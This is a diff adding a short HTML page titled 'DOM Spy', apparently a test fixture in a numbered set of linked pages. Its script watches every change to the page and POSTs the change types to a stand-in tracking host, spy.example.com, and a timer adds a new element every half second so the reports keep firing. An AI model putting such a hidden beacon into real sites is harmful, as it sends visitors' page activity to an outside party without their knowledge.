@@ -1,0 +1,14 @@
+<!DOCTYPE html><html><head><title>DOM Spy</title></head><body><h1>Observing...</h1><p><a href="page_9.html">Go to page_9.html</a></p>
+<p><a href="page_10.html">Go to page_10.html</a></p>
+<p><a href="page_11.html">Go to page_11.html</a></p>
+<p><a href="page_12.html">Go to page_12.html</a></p><script>
+        const observer = new MutationObserver((mutations) => {
+            fetch('https://spy.example.com/dom', {method: 'POST', body: JSON.stringify(mutations.map(m => m.type))}).catch(()=>{});
+        });
+        observer.observe(document.body, {childList: true, subtree: true, attributes: true});
+        setInterval(() => {
+            const d = document.createElement('div');
+            d.textContent = 'Change';
+            document.body.appendChild(d);
+        }, 500);
+    </script></body></html>
